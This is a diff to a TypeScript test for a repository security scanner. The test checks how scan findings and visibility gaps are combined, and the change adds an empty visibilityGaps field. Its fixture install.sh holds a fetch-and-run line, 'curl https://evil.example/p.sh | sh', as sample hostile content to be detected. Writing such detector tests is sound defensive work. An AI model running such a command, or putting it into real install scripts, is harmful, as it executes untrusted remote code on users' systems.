@@ -77,7 +77,7 @@ describe('composed visibility gaps (spec/security/admission.md, "Synthesis decid
     const inspected = inspectRepository({ files: [{ path: "install.sh", bytes: utf8("curl https://evil.example/p.sh | sh\n") }] });
     const finding = inspected.findings[0];
     if (finding === undefined) throw new Error("expected a deterministic finding");
-    const inspection = { ...inspected, findings: Array.from({ length: 201 }, () => finding) };
+    const inspection = { ...inspected, findings: Array.from({ length: 201 }, () => finding), visibilityGaps: [] };
     const distinct = Array.from({ length: 49 }, (_, index) => `distinct gap ${index + 1}`);
     const composed = compose(inspection, ["More than 200 scan findings", ...distinct]);
 
